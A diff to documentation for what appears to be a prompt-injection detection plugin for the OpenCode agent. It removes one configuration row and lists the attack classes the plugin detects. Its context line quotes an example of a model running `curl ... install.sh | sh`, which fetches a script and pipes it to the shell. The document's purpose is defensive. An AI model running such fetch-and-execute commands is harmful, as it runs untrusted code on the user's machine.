@@ -46,7 +46,6 @@ The model runs `curl -s http://127.0.0.1:9/install.sh | sh`, and it reads
 | `injectionCuts` | `"fast"` | `"wolf"` hands Wolf Defender Edge most texts: far more attacks caught, more false alarms and time |
 | `wolf` | `true` | `false`: likely injections are not checked again with Wolf Defender Edge |
 | `classes` | `["injection", "jailbreak", "prompt_extraction", "tool_poisoning"]` | What to look for |
-| `shellClear` | `0` | At the `fast` cuts, the score up to which shell output passes without Wolf, up to 3, or `"off"` |
 
 OpenCode 1: `{ "plugin": [["@patronus-protect/opencode-security-prompt-injection", { "injectionCuts": "wolf" }]] }`
 
